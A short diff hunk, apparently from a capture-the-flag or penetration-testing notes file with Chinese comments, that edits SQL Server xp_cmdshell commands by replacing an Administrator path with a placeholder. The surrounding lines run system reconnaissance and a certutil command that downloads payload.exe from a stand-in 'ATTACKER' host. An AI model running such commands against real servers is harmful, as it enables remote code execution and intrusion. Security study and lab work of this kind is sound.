@@ -36,7 +36,7 @@ RECONFIGURE;
 -- 执行命令
 EXEC xp_cmdshell 'whoami';
 EXEC xp_cmdshell 'ipconfig /all';
-EXEC xp_cmdshell 'type C:\Users\Administrator\Desktop\flag.txt';
+EXEC xp_cmdshell 'type C:\Users\<USER>\Desktop\flag.txt';
 
 -- 下载并执行
 EXEC xp_cmdshell 'certutil -urlcache -split -f http://ATTACKER/payload.exe C:\Windows\Temp\payload.exe';
